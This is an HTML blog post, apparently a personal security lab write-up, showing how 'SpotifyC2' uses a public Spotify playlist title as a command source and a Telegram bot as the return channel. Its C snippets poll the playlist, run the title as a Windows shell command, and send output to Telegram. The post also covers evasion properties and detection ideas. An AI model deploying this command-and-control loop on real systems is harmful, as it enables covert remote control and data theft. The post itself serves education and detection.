@@ -1,0 +1,746 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="HandheldFriendly" content="True">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5">
+    <meta name="description" content="My beginner-friendly SpotifyC2 lab: using a Spotify playlist as a command channel, Telegram for results, and a Windows VM for safe testing.">
+    <meta property="og:type" content="article">
+    <meta property="og:title" content="SpotifyC2: Turning a Playlist into a Command Channel in My Windows Lab">
+    <meta property="og:site_name" content="Mihir | surf_excel">
+    <meta property="og:description" content="A complete first-person walkthrough of my authorized SpotifyC2 simulation, from C2 basics and setup to source code, testing, limitations, and detection ideas.">
+    <meta property="og:locale" content="en_US">
+    <meta property="og:url" content="https://surf-excel.github.io/2026/07/26/spotifyc2/">
+    <meta property="og:image" content="https://surf-excel.github.io/2026/07/26/spotifyc2/images/spotify-playlist-command-channel.png">
+    <meta property="article:published_time" content="2026-07-26T00:00:00.000Z">
+    <meta property="article:modified_time" content="2026-07-26T00:00:00.000Z">
+    <meta property="article:author" content="Mihir">
+    <meta name="twitter:card" content="summary_large_image">
+    <title>SpotifyC2: Turning a Playlist into a Command Channel in My Windows Lab</title>
+
+    <link rel="shortcut icon" href="/images/profile-anime.png">
+    <link rel="icon" type="image/png" href="/images/profile-anime.png" sizes="192x192">
+    <link rel="apple-touch-icon" sizes="180x180" href="/images/profile-anime.png">
+
+    <link rel="stylesheet" href="/css/style.css">
+    <link rel="stylesheet" href="/css/blog.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous">
+    <style>
+      .spotifyc2-body {
+        --spotify-green: #168a43;
+        --telegram-blue: #1677a8;
+        --lab-amber: #9a6700;
+        --ink-soft: #aeb8b2;
+        --line-soft: rgba(224, 226, 210, 0.22);
+      }
+
+      .spotifyc2-body .lede {
+        font-size: 1.08rem;
+        color: #d8e1dd;
+      }
+
+      .spotifyc2-body a {
+        overflow-wrap: anywhere;
+      }
+
+      .spotifyc2-body figure {
+        margin: 1.7rem 0;
+      }
+
+      .spotifyc2-body figure img {
+        display: block;
+        width: 100%;
+        max-width: 100%;
+        height: auto;
+        margin: 0;
+        border: 1px solid var(--line-soft);
+        border-radius: 6px;
+      }
+
+      .spotifyc2-body figcaption {
+        margin-top: 0.65rem;
+        color: var(--ink-soft);
+        font-size: 0.9rem;
+        line-height: 1.5;
+      }
+
+      .spotifyc2-body .image-pair {
+        display: grid;
+        grid-template-columns: repeat(2, minmax(0, 1fr));
+        gap: 18px;
+        align-items: start;
+        margin: 1.7rem 0;
+      }
+
+      .spotifyc2-body .image-pair figure {
+        margin: 0;
+      }
+
+      .spotifyc2-body .image-pair img {
+        aspect-ratio: 4 / 3;
+        object-fit: contain;
+        background: #10171a;
+      }
+
+      .spotifyc2-body .lab-note,
+      .spotifyc2-body .warning-note,
+      .spotifyc2-body .plain-note {
+        margin: 1.5rem 0;
+        padding: 1rem 1.1rem;
+        border-left: 4px solid var(--spotify-green);
+        background: #11241b;
+      }
+
+      .spotifyc2-body .warning-note {
+        border-left-color: var(--lab-amber);
+        background: #2a2414;
+      }
+
+      .spotifyc2-body .plain-note {
+        border-left-color: var(--telegram-blue);
+        background: #10232b;
+      }
+
+      .spotifyc2-body .lab-note strong,
+      .spotifyc2-body .warning-note strong,
+      .spotifyc2-body .plain-note strong {
+        display: block;
+        margin-bottom: 0.35rem;
+      }
+
+      .spotifyc2-body .diagram {
+        max-width: 570px;
+        margin: 1.4rem auto;
+        border-top: 3px solid var(--spotify-green);
+      }
+
+      .spotifyc2-body .diagram.telegram-path {
+        border-top-color: var(--telegram-blue);
+      }
+
+      .spotifyc2-body .feature-list {
+        columns: 2;
+        column-gap: 2rem;
+        margin: 1.4rem 0;
+      }
+
+      .spotifyc2-body .feature-list li {
+        break-inside: avoid;
+        margin-bottom: 0.55rem;
+      }
+
+      .spotifyc2-body .fact-table {
+        width: 100%;
+        margin: 1.5rem 0;
+        border-collapse: collapse;
+        font-size: 0.94rem;
+      }
+
+      .spotifyc2-body .fact-table th,
+      .spotifyc2-body .fact-table td {
+        padding: 0.75rem;
+        border: 1px solid var(--line-soft);
+        text-align: left;
+        vertical-align: top;
+      }
+
+      .spotifyc2-body .fact-table th {
+        width: 28%;
+        background: #182126;
+      }
+
+      .spotifyc2-body pre {
+        max-width: 100%;
+        margin: 1.25rem 0;
+        padding: 1rem;
+        overflow-x: auto;
+        border: 1px solid #2e3540;
+        border-radius: 6px;
+        background: #161a20;
+        color: #eef1f5;
+        font-size: 0.84rem;
+        line-height: 1.55;
+        white-space: pre;
+      }
+
+      .spotifyc2-body pre code {
+        padding: 0;
+        background: transparent;
+        color: inherit;
+        white-space: inherit;
+      }
+
+      .spotifyc2-body .code-label {
+        display: block;
+        margin-bottom: -0.85rem;
+        color: var(--ink-soft);
+        font-size: 0.82rem;
+        font-weight: 700;
+      }
+
+      .spotifyc2-body .small-shot {
+        max-width: 420px;
+      }
+
+      .spotifyc2-body .checklist li {
+        margin-bottom: 0.45rem;
+      }
+
+      @media (max-width: 760px) {
+        .spotifyc2-body .feature-list {
+          columns: 1;
+        }
+      }
+
+      @media (max-width: 620px) {
+        .spotifyc2-body .image-pair {
+          grid-template-columns: 1fr;
+        }
+
+        .spotifyc2-body .fact-table,
+        .spotifyc2-body .fact-table tbody,
+        .spotifyc2-body .fact-table tr,
+        .spotifyc2-body .fact-table th,
+        .spotifyc2-body .fact-table td {
+          display: block;
+          width: 100%;
+        }
+
+        .spotifyc2-body .fact-table tr {
+          margin-bottom: 0.8rem;
+        }
+
+        .spotifyc2-body pre {
+          font-size: 0.76rem;
+        }
+      }
+    </style>
+</head>
+<body class="blog-theme max-width mx-auto px3 ltr">
+  <div class="content index py4">
+    <header id="header">
+      <a class="u-url u-uid" href="/">
+        <img id="logo" alt="" class="u-logo" src="/images/profile-anime.png">
+        <div id="title">
+          <h1 class="p-name">Mihir | surf_excel</h1>
+        </div>
+      </a>
+      <div id="nav">
+        <ul>
+          <li class="icon">
+            <a href="#" aria-label="Menu"><i class="fa-solid fa-bars fa-2x"></i></a>
+          </li>
+          <li><a href="/">Home</a></li>
+          <li><a href="/about/">About</a></li>
+          <li><a href="/archives/">Writing</a></li>
+          <li><a href="/links/">Links</a></li>
+          <li><a href="/search/">Search</a></li>
+        </ul>
+      </div>
+    </header>
+
+    <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+      <header>
+        <h1 class="posttitle p-name" itemprop="name headline">SpotifyC2: Turning a Playlist into a Command Channel in My Windows Lab</h1>
+        <div class="meta">
+          <span class="author p-author h-card" itemprop="author" itemscope itemtype="http://schema.org/Person">
+            <span class="p-name" itemprop="name">surf_excel</span>
+          </span>
+          <div class="postdate">
+            <time datetime="2026-07-26T00:00:00.000Z" class="dt-published" itemprop="datePublished">2026-07-26</time>
+          </div>
+        </div>
+      </header>
+
+      <div class="content e-content spotifyc2-body" itemprop="articleBody">
+        <p class="lede">A Spotify playlist normally holds music. In this lab, I used its title to hold a Windows command, let a small client read that title, and received the command output through a Telegram bot. It sounds strange at first, so in this post I will explain the whole idea from zero and show exactly what I tested inside my own virtual machine.</p>
+
+        <div class="lab-note">
+          <strong>Authorized lab only</strong>
+          I ran this experiment on a disposable Windows VM that I control. SpotifyC2 is a security research project, not something to place on another person's computer. Please use this workflow only in a system and network where you have explicit permission.
+        </div>
+
+        <figure>
+          <img src="/2026/07/26/spotifyc2/images/spotify-playlist-command-channel.png" alt="Public Spotify playlist named whoami used as the command channel">
+          <figcaption>My public test playlist with <code>whoami</code> as its title. The songs are not involved in command execution; the playlist title is the important field.</figcaption>
+        </figure>
+
+        <h2>First, what is a C2 server?</h2>
+
+        <p><strong>C2</strong> means <strong>command and control</strong>. At the simplest level, it is a way for an operator to send instructions to a client running on another machine and receive information back. Security teams study C2 because the same general pattern appears in remote administration tools, red-team frameworks, malware, and threat-emulation labs.</p>
+
+        <p>A traditional C2 setup often has these parts:</p>
+
+        <ul>
+          <li><strong>Operator:</strong> the person issuing a command.</li>
+          <li><strong>C2 server:</strong> the central service that stores commands and receives results.</li>
+          <li><strong>Agent or client:</strong> the program on the test machine that asks for work, runs it, and returns output.</li>
+          <li><strong>Communication channel:</strong> HTTP, DNS, a message queue, or another route used to move the data.</li>
+        </ul>
+
+        <p>Calling something a "server" does not only mean a large physical computer. In this context, it means the network-side component that waits for or distributes messages. A normal C2 server might be a VPS running a custom panel and API.</p>
+
+        <p>SpotifyC2 is interesting because it does <em>not</em> require that dedicated server. It borrows two legitimate cloud services for two different directions:</p>
+
+        <ul>
+          <li>I place a command in a <strong>Spotify playlist title</strong>.</li>
+          <li>The Windows client polls Spotify's public oEmbed endpoint and reads that title.</li>
+          <li>The client runs the title as a Windows shell command.</li>
+          <li>The client sends captured standard output to a <strong>Telegram bot chat</strong>.</li>
+        </ul>
+
+        <p>Spotify therefore acts like a simple command drop, while Telegram acts like the return channel. That is why the project describes itself as a cloud-assisted command channel rather than a full C2 platform.</p>
+
+        <h2>Architecture</h2>
+
+        <p>The complete architecture has a command path and a return path. I act as the operator at both ends: first I publish the instruction through Spotify, and later I read the result delivered through Telegram.</p>
+
+        <pre class="diagram" role="img" aria-label="Complete SpotifyC2 architecture from operator through Spotify and the Windows client to Telegram"><code>Operator
+   |
+   v
+Spotify Playlist Title
+   |
+   v
+Spotify oEmbed API
+   |
+   v
+SpotifyC2 Client
+   |
+   v
+Execute Command
+   |
+   v
+Capture stdout
+   |
+   v
+Telegram Bot API
+   |
+   v
+Operator Receives Output</code></pre>
+
+        <p>Spotify never connects directly to my VM. The client initiates an HTTPS request to the public oEmbed endpoint, extracts the title, and passes it to Windows. After execution, the same client initiates a separate HTTPS request to Telegram.</p>
+
+        <h2>How It Works</h2>
+
+        <p>Inside the client, one polling cycle follows this exact sequence:</p>
+
+        <pre class="diagram telegram-path" role="img" aria-label="SpotifyC2 polling and command execution sequence"><code>Spotify Playlist
+   |
+   v
+Poll Spotify every 20 seconds
+   |
+   v
+Read Playlist Title
+   |
+   v
+Extract Command
+   |
+   v
+Execute with _popen()
+   |
+   v
+Capture Command Output
+   |
+   v
+URL Encode Response
+   |
+   v
+Send Output to Telegram Bot</code></pre>
+
+        <p>The loop remembers the previous title, so it executes only when the playlist title changes. If Spotify cannot be reached or the title cannot be extracted, the client waits and tries again instead of executing an empty value.</p>
+
+        <h2>Features</h2>
+
+        <ul class="feature-list">
+          <li>No Spotify Web API credentials required</li>
+          <li>No Spotify OAuth authentication</li>
+          <li>Uses Spotify's public oEmbed endpoint</li>
+          <li>Spotify playlist title used as the command channel</li>
+          <li>Telegram Bot API used for command output</li>
+          <li>HTTPS communication through libcurl</li>
+          <li>Automatic command polling</li>
+          <li>Duplicate-command suppression</li>
+          <li>Dynamic memory management</li>
+          <li>Windows command execution using <code>_popen()</code></li>
+          <li>Lightweight single-file implementation</li>
+          <li>No dedicated C2 server required</li>
+        </ul>
+
+        <h2>Project Structure</h2>
+
+        <p>The README describes the source generically as <code>main.c</code>, while the current repository stores the single implementation file as <code>SpotifyC2.c</code>. Its logical structure is:</p>
+
+        <pre class="diagram" aria-label="SpotifyC2 source file and function structure"><code>SpotifyC2/
+|
+\-- SpotifyC2.c
+    |
+    +-- main()
+    |   Polls for changed commands
+    |   Coordinates execution and delivery
+    |
+    +-- GetCommandFromSpotify()
+    |   Downloads playlist metadata
+    |   Extracts the playlist title
+    |
+    +-- RunCommand()
+    |   Executes the Windows command
+    |   Captures stdout
+    |
+    +-- SendToTelegram()
+    |   Sends command output
+    |   Uses the Telegram Bot API
+    |
+    +-- SaveData()
+    |   Receives libcurl response chunks
+    |   Expands and stores downloaded data
+    |
+    \-- URLEncode()
+        Encodes output before transmission</code></pre>
+
+        <h2>How this differs from a normal C2</h2>
+
+        <p>In a more conventional C2 design, I would rent or host a server, run a listener or web API on it, point the client toward that server's domain or IP address, and collect results there. I would also need to maintain the server, protect its panel, configure TLS, store data, and keep the address reachable.</p>
+
+        <p>SpotifyC2 moves those responsibilities onto existing cloud platforms. Spotify already publishes the playlist metadata, and Telegram already operates a message-delivery API. The client only needs to know a playlist ID, bot token, and chat ID. There is no custom dashboard, database, public VPS, or inbound listener in this small demonstration.</p>
+
+        <table class="fact-table">
+          <thead>
+            <tr>
+              <th scope="col">Question</th>
+              <th scope="col">Traditional C2</th>
+              <th scope="col">SpotifyC2 lab</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <th scope="row">Where is the command stored?</th>
+              <td>Usually on an operator-controlled server.</td>
+              <td>In the title of a public Spotify playlist.</td>
+            </tr>
+            <tr>
+              <th scope="row">Where does output go?</th>
+              <td>Back to the same server or another operator service.</td>
+              <td>To a Telegram bot chat through <code>sendMessage</code>.</td>
+            </tr>
+            <tr>
+              <th scope="row">What address is contacted?</th>
+              <td>A custom domain or IP that can become a clear indicator.</td>
+              <td>Spotify and Telegram domains that also carry normal user traffic.</td>
+            </tr>
+            <tr>
+              <th scope="row">Who maintains the infrastructure?</th>
+              <td>The operator maintains the server, listener, certificates, and availability.</td>
+              <td>Spotify and Telegram maintain the public HTTPS infrastructure.</td>
+            </tr>
+            <tr>
+              <th scope="row">How capable is it?</th>
+              <td>Can support authentication, sessions, task queues, file transfer, multiple agents, and detailed control.</td>
+              <td>A minimal one-client research loop with a short command field and truncated text output.</td>
+            </tr>
+          </tbody>
+        </table>
+
+        <h2>Why I did not need port forwarding</h2>
+
+        <p>Port forwarding is normally needed when a service <strong>inside</strong> a private network must accept a new connection coming <strong>from outside</strong>. A home router uses Network Address Translation (NAT), so an unsolicited Internet connection does not automatically know which internal machine should receive it. A forwarding rule maps a public router port to a chosen private IP address and port.</p>
+
+        <p>My SpotifyC2 client never waits for an inbound connection. It starts both network conversations from inside the VM:</p>
+
+        <ol>
+          <li>The client creates an outbound HTTPS connection to Spotify on TCP port 443.</li>
+          <li>The NAT device records that temporary outbound connection and allows the matching response back to the VM.</li>
+          <li>After execution, the client creates another outbound HTTPS connection to Telegram on TCP port 443.</li>
+          <li>Telegram's response returns through the NAT state that already belongs to that connection.</li>
+        </ol>
+
+        <p>This is the same broad connection direction used when a browser opens a website. I did not expose a port on the Windows guest, run a public listener on my router, buy a public IP, or configure a dynamic DNS name. The client "calls out" to services that are already reachable.</p>
+
+        <div class="plain-note">
+          <strong>No port forwarding does not mean no network control</strong>
+          The VM still needed outbound Internet access and working DNS. An organization can block, proxy, inspect, or restrict those outbound requests. Egress filtering matters precisely because many modern command channels are client-initiated.
+        </div>
+
+        <h2>Why it can be harder to notice</h2>
+
+        <p>This design can remove some of the easiest indicators associated with a basic self-hosted C2. There is no newly registered command domain, unusual open server port, or single unknown VPS address to block. Spotify and Telegram are well-known services, so a simple rule such as "alert on every connection to this domain" would create noise or disrupt legitimate users.</p>
+
+        <p>HTTPS also encrypts the request path and content while it travels across the network. A device that sees only basic flow metadata may observe a process connecting to Spotify or Telegram without seeing the playlist title or Telegram message. The default 20-second interval produces small, infrequent requests rather than a continuous high-bandwidth stream, and no inbound connection needs to cross the perimeter firewall.</p>
+
+        <p>Those properties make the traffic <strong>less obvious to a basic network-only rule</strong>, but I would not call it undetectable. The endpoint still knows which executable opened the connection. It can see the program create a shell, observe command-line activity, record child processes, and correlate a Spotify request with later Telegram traffic. A proxy may also identify the exact hosts or API paths, and periodic 20-second timing is itself a pattern.</p>
+
+        <p>The key distinction for me is this: SpotifyC2 can blend its <em>destinations</em> into legitimate cloud traffic, but it cannot automatically make its <em>behavior</em> legitimate. Good detection combines network, process, identity, and timing evidence instead of trusting a domain name by itself.</p>
+
+        <p>I used a fresh VM because command execution experiments should have a boundary. A snapshot gave me a clean return point, NAT avoided placing the guest directly on my physical LAN, and I kept personal accounts and data outside the guest.</p>
+
+        <figure>
+          <img src="/2026/07/26/spotifyc2/images/vmware-lab-boot.png" alt="Windows 10 x64 virtual machine at the VMware boot manager">
+          <figcaption>My Windows 10 x64 VMware guest before the test. The screenshot also records the lab resources and NAT network mode.</figcaption>
+        </figure>
+
+        <h2>Step 1: I created the Spotify command channel</h2>
+
+        <p>I created a new Spotify playlist and made it public. There is no need to add special audio because the client does not read the tracks. It reads only the playlist metadata, specifically the title.</p>
+
+        <p>The playlist URL follows this general shape:</p>
+
+        <pre><code>https://open.spotify.com/playlist/&lt;PLAYLIST_ID&gt;?si=...</code></pre>
+
+        <p>The long value between <code>/playlist/</code> and the next <code>?</code> is the playlist ID. I copied only that ID into the source configuration. For my first harmless test, I renamed the playlist to <code>whoami</code>. Later I changed it to <code>ipconfig</code> and <code>systeminfo</code>.</p>
+
+        <div class="plain-note">
+          <strong>Why must the playlist be public?</strong>
+          The client uses Spotify's public oEmbed response and does not perform Spotify OAuth login. If the playlist metadata is not publicly available, this approach cannot retrieve its title in the expected way.
+        </div>
+
+        <p>Renaming a playlist can take a moment to appear through every Spotify layer. The code also adds a changing timestamp parameter to the oEmbed request to reduce the chance of receiving a cached response.</p>
+
+        <h2>Step 2: I created the Telegram return channel</h2>
+
+        <p>Next I opened the verified <strong>BotFather</strong> account in Telegram. BotFather is Telegram's official bot-management bot. I sent <code>/newbot</code>, chose a display name, and then chose a unique username ending in <code>bot</code>.</p>
+
+        <figure class="small-shot">
+          <img src="/2026/07/26/spotifyc2/images/botfather-bot-creation.png" alt="Creating the domathmihir Telegram bot through BotFather">
+          <figcaption>BotFather accepted my bot name and username. The next message contains the HTTP API token, so I deliberately kept the secret out of this post.</figcaption>
+        </figure>
+
+        <p>BotFather then returned an HTTP API token. That token is effectively the bot's password: anyone who has it can call the bot API. I kept it private, did not place it in a screenshot, and used a placeholder in every example below.</p>
+
+        <p>I also needed the numeric chat ID where results should arrive. My simple setup process was:</p>
+
+        <ol>
+          <li>Open the new bot's chat and press <strong>Start</strong>.</li>
+          <li>Send it a small message such as <code>hello</code>.</li>
+          <li>In the disposable lab browser, request <code>https://api.telegram.org/bot&lt;TOKEN&gt;/getUpdates</code>.</li>
+          <li>Find <code>message.chat.id</code> in the JSON response and copy that number.</li>
+        </ol>
+
+        <h2>Step 3: I prepared libcurl and the build</h2>
+
+        <p>The project is written in C and uses <strong>libcurl</strong> for HTTPS requests. In Visual Studio I created or opened an x64 C/C++ project, added <code>SpotifyC2.c</code>, and selected the <strong>Release</strong> and <strong>x64</strong> configuration. Then I configured the libcurl package paths:</p>
+
+        <ol>
+          <li>Add the libcurl <code>include</code> directory under C/C++ additional include directories.</li>
+          <li>Add the x64 library directory under Linker additional library directories.</li>
+          <li>Add the matching curl import library, commonly <code>libcurl.lib</code>, under Linker input dependencies.</li>
+          <li>After building, place the matching <code>libcurl-x64.dll</code> beside the generated executable if the selected package uses dynamic linking.</li>
+        </ol>
+
+        <figure class="small-shot">
+          <img src="/2026/07/26/spotifyc2/images/spotifyc2-build-artifacts.png" alt="SpotifyC2 executable and libcurl x64 DLL in the same Windows folder">
+          <figcaption>My small runtime folder: the compiled SpotifyC2 executable and the matching libcurl x64 DLL together.</figcaption>
+        </figure>
+
+        <p>Library filenames and extra dependencies can differ between libcurl distributions, so I kept the architecture consistent: x64 application, x64 import library, and x64 DLL. Mixing x86 and x64 files usually produces a linker or startup error.</p>
+
+        <h2>Step 4: I configured the source</h2>
+
+        <p>At the top of the source, I replaced three placeholders and left the polling interval at 20 seconds:</p>
+
+        <span class="code-label">SpotifyC2.c - lab configuration</span>
+        <pre><code>#define PLAYLIST_ID "&lt;YOUR_PLAYLIST_ID&gt;"
+#define TELEGRAM_BOT_TOKEN "&lt;YOUR_BOT_TOKEN&gt;"
+#define TELEGRAM_CHAT_ID "&lt;YOUR_CHAT_ID&gt;"
+#define SLEEP_SECONDS 20</code></pre>
+
+        <p><code>PLAYLIST_ID</code> tells the client which public playlist to read. <code>TELEGRAM_BOT_TOKEN</code> authenticates the Telegram API request. <code>TELEGRAM_CHAT_ID</code> selects the result destination. Finally, <code>SLEEP_SECONDS</code> controls how long the client waits between checks.</p>
+
+        <p>Hardcoding secrets is convenient for a disposable demo, but it is not good credential management. A real research tool should load secrets from a protected configuration or secret store, restrict file access, and rotate them after the experiment.</p>
+
+        <h2>How the source works</h2>
+
+        <p>The repository has one C source file, but it separates the flow into small functions. Reading those functions made the whole project much easier for me to understand.</p>
+
+        <h3>1. Downloading the playlist title</h3>
+
+        <p><code>GetCommandFromSpotify()</code> builds a public oEmbed URL for the configured playlist. The timestamp at the end changes on each request. libcurl downloads the response into dynamically allocated memory through the <code>SaveData()</code> callback.</p>
+
+        <span class="code-label">Simplified command retrieval</span>
+        <pre><code>sprintf(Url,
+    "https://open.spotify.com/oembed?"
+    "url=https://open.spotify.com/playlist/%s&amp;_=%d",
+    PLAYLIST_ID,
+    time(NULL));
+
+curl_easy_setopt(Curl, CURLOPT_URL, Url);
+curl_easy_setopt(Curl, CURLOPT_WRITEFUNCTION, SaveData);
+curl_easy_setopt(Curl, CURLOPT_WRITEDATA, &amp;SpotifyCommand);
+curl_easy_perform(Curl);</code></pre>
+
+        <p>The response is JSON-like metadata containing a <code>title</code> field. The implementation searches the downloaded text for <code>"title":"</code>, copies the following characters up to the next quote, and returns that new string as the command.</p>
+
+        <span class="code-label">Extracting the title</span>
+        <pre><code>char* Title = strstr(SpotifyCommand.data, "\"title\":\"");
+Title += 9;
+
+char* TitleEnd = strstr(Title, "\"");
+int TitleLength = (int)(TitleEnd - Title);
+
+char* Command = malloc(TitleLength + 1);
+strncpy(Command, Title, TitleLength);
+Command[TitleLength] = '\0';</code></pre>
+
+        <p>This makes the project compact, but it is a fragile way to parse JSON. Escaped quotes or a changed response format could break it. A proper JSON parser would be safer and easier to validate.</p>
+
+        <h3>2. Running the command</h3>
+
+        <p><code>RunCommand()</code> passes the playlist title to Windows through <code>_popen()</code>. The <code>"r"</code> mode opens a pipe so the client can read the command's standard output.</p>
+
+        <span class="code-label">Command execution and stdout capture</span>
+        <pre><code>FILE* pipe = _popen(command, "r");
+char buffer[256];
+char* output = malloc(1);
+output[0] = '\0';
+
+while (fgets(buffer, sizeof(buffer), pipe) != NULL) {
+    totalSize += strlen(buffer);
+    output = realloc(output, totalSize + 1);
+    strcat(output, buffer);
+}
+
+_pclose(pipe);</code></pre>
+
+        <p>Because the title is passed directly to a shell, it is not merely data anymore - it becomes code to execute. That is the core security-sensitive behavior. The function captures stdout, but a program that writes only to stderr may appear to return nothing unless the command redirects stderr, for example with <code>2&gt;&amp;1</code>.</p>
+
+        <h3>3. Sending output to Telegram</h3>
+
+        <p><code>SendToTelegram()</code> limits long output, URL-encodes it, and calls Telegram's <code>sendMessage</code> method. It formats the command name above the result so the chat stays readable.</p>
+
+        <span class="code-label">Simplified Telegram delivery</span>
+        <pre><code>char* encodedMessage = URLEncode(truncated);
+
+sprintf(url,
+    "https://api.telegram.org/bot%s/sendMessage?"
+    "chat_id=%s&amp;text=[%s]%%0A%%0A%s",
+    TELEGRAM_BOT_TOKEN,
+    TELEGRAM_CHAT_ID,
+    CommandName,
+    encodedMessage);
+
+curl_easy_setopt(curl, CURLOPT_URL, url);
+curl_easy_perform(curl);</code></pre>
+
+        <p>The source keeps the output around 4,000 characters because Telegram messages have a size limit. This means large command results are truncated rather than split into multiple messages.</p>
+
+        <h3>4. Polling and ignoring duplicates</h3>
+
+        <p>The main loop remembers the previous playlist title. If the title has not changed, it skips execution and sleeps again. This is important: without the comparison, a title such as <code>whoami</code> would execute every 20 seconds forever.</p>
+
+        <span class="code-label">The duplicate-command check</span>
+        <pre><code>while (1) {
+    char* Command = GetCommandFromSpotify();
+
+    if (LastCommand != NULL &amp;&amp;
+        strcmp(LastCommand, Command) == 0) {
+        printf("[*] Command unchanged, skipping...\n");
+        Sleep(SLEEP_SECONDS * 1000);
+        continue;
+    }
+
+    char* output = RunCommand(Command);
+    SendToTelegram(output, Command);
+    LastCommand = Command;
+    Sleep(SLEEP_SECONDS * 1000);
+}</code></pre>
+
+        <p>In the actual source, the loop also checks allocation and network failures and frees its dynamic buffers. The complete implementation is available in the <a href="https://github.com/NirvanaOn/SpotifyC2/blob/main/SpotifyC2.c">SpotifyC2.c source</a>.</p>
+
+        <h2>Step 5: I ran the simulation</h2>
+
+        <p>After building, I took another VM snapshot, opened the executable, and watched its console. The client printed its configured playlist ID, polled Spotify, discovered <code>whoami</code>, executed it, and reported that the Telegram API accepted the output.</p>
+
+        <figure>
+          <img src="/2026/07/26/spotifyc2/images/spotifyc2-running-lab.png" alt="Spotify playlist and SpotifyC2 client running side by side in a Windows VM">
+          <figcaption>The complete loop in one view: I changed the Spotify playlist title on the left, while the client inside my Windows VM polled it, executed <code>whoami</code>, and then skipped the unchanged title on later polls.</figcaption>
+        </figure>
+
+        <p>My exact observation was:</p>
+
+        <ol>
+          <li>The console announced a poll.</li>
+          <li>It printed <code>Executing: "whoami"</code>.</li>
+          <li>The local output was 21 bytes.</li>
+          <li>Telegram returned JSON containing <code>"ok":true</code>.</li>
+          <li>Twenty seconds later, the same title was detected as unchanged and skipped.</li>
+        </ol>
+
+        <p>I then renamed the playlist from <code>whoami</code> to <code>ipconfig</code>. On the next successful poll, the string comparison saw a new title, so the client ran the new command. I repeated the process with <code>systeminfo</code>.</p>
+
+        <figure>
+          <img src="/2026/07/26/spotifyc2/images/telegram-command-output.png" alt="Telegram bot returning whoami, ipconfig, and systeminfo output from the Windows VM">
+          <figcaption>Results arriving in my Telegram chat. The bot labels each response with the command and returns information from the isolated Windows guest, including the private NAT address and VM system details.</figcaption>
+        </figure>
+
+        <p>The output confirmed that the experiment stayed inside the expected guest. <code>whoami</code> returned the VM's local user, <code>ipconfig</code> showed the private <code>192.168.68.131</code> address and gateway, and <code>systeminfo</code> identified Windows 10 Education running on VMware virtual hardware.</p>
+
+        <h2>What the security products showed</h2>
+
+        <div class="image-pair">
+          <figure>
+            <img src="/2026/07/26/spotifyc2/images/windows-security-lab.png" alt="Windows Security showing no active alerts while SpotifyC2 runs nearby">
+            <figcaption>Windows Security reported no immediate action while the client console was polling in my test.</figcaption>
+          </figure>
+          <figure>
+            <img src="/2026/07/26/spotifyc2/images/eset-network-observation.png" alt="Telegram output and command console beside an ESET protected status screen">
+            <figcaption>I also observed the same general command-and-result pattern in a protected test environment while ESET showed its normal protected status.</figcaption>
+          </figure>
+        </div>
+
+        <p>I want to be careful with what these screenshots prove. A green antivirus dashboard does <strong>not</strong> prove that a technique is invisible, undetectable, or safe. It only shows that no obvious prevention alert was visible at that moment under that product configuration.</p>
+
+        <p>Detection can happen in many other places: endpoint telemetry, child-process events, DNS logs, proxy records, TLS destination metadata, behavioral rules, cloud-service monitoring, or a later analyst investigation. Prevention and visibility are different questions.</p>
+
+        <h2>Important limitations I noticed</h2>
+
+        <ul>
+          <li><strong>No command authentication:</strong> the playlist title is treated as trusted code. Anyone able to edit that playlist can influence what the client executes.</li>
+          <li><strong>Public command text:</strong> a public playlist exposes its title, so commands are not secret.</li>
+          <li><strong>Hardcoded Telegram credentials:</strong> the compiled file contains the token and chat ID unless the source is redesigned.</li>
+          <li><strong>Polling delay:</strong> the default interval adds up to about 20 seconds of latency, plus service and caching delays.</li>
+          <li><strong>Duplicate suppression:</strong> repeating the same command requires changing the title to something else first, because unchanged titles are skipped.</li>
+          <li><strong>Output truncation:</strong> results longer than roughly 4,000 characters are cut rather than paginated.</li>
+          <li><strong>Stdout-focused capture:</strong> stderr is not automatically combined with stdout.</li>
+          <li><strong>Brittle parsing:</strong> searching JSON with <code>strstr()</code> assumes a particular response layout.</li>
+          <li><strong>No persistence:</strong> the sample is simply an executable loop. It does not install a service or start itself after reboot.</li>
+          <li><strong>Visible execution chain:</strong> a security tool can observe the client creating a command shell and its child processes.</li>
+        </ul>
+
+        <div class="warning-note">
+          <strong>TLS verification needs to be fixed</strong>
+          The current source sets <code>CURLOPT_SSL_VERIFYPEER</code> to <code>0L</code> for its HTTPS requests. That disables certificate verification and makes a man-in-the-middle response easier. I accepted the upstream behavior only inside this disposable demonstration. A safer version should keep peer verification enabled, set host verification to <code>2L</code>, and use a trusted CA bundle.
+        </div>
+
+        <h2>How I would detect this in a real environment</h2>
+
+        <p>The most useful lesson for me was not "Spotify bypasses security." The useful lesson was that defenders need to connect several ordinary-looking events. Spotify and Telegram are both legitimate services, but the surrounding process behavior can still be unusual.</p>
+
+        <ul class="checklist">
+          <li>Look for a non-browser executable contacting <code>open.spotify.com/oembed</code> at a regular interval.</li>
+          <li>Correlate that process with later traffic to <code>api.telegram.org</code>, especially the bot API and <code>sendMessage</code> route.</li>
+          <li>Alert when an unfamiliar binary repeatedly creates <code>cmd.exe</code> or other administrative child processes.</li>
+          <li>Inspect periodic network timing. A fixed 20-second pattern can be more informative than either domain by itself.</li>
+          <li>Use application control so unsigned or unapproved executables cannot run from user-writable folders.</li>
+          <li>Search files and memory for static strings such as the oEmbed URL, Telegram bot API URL, or a hardcoded token format.</li>
+          <li>Record DNS, proxy, process-creation, and command-line telemetry together so an analyst can reconstruct the full sequence.</li>
+        </ul>
+
+        <p>A strong detection would avoid blocking all Spotify or Telegram traffic. Instead, it would combine destination, process identity, parent-child relationships, request cadence, and the host's role. A developer workstation using Telegram in a browser is different from a newly dropped executable polling oEmbed and spawning a shell.</p>
+
+        <h2>What I learned</h2>
+
+        <p>SpotifyC2 is small, but it demonstrates an important security idea very clearly: a command channel does not need to look like a classic C2 website. A public metadata field can carry an instruction, and another legitimate API can carry the result.</p>
+
+        <p>Building it myself helped me understand every boundary. Spotify did not run anything. Telegram did not run anything. The local client created the dangerous bridge by treating remote playlist text as a Windows command. That distinction is important both for developers reviewing code and for defenders building detections.</p>
+
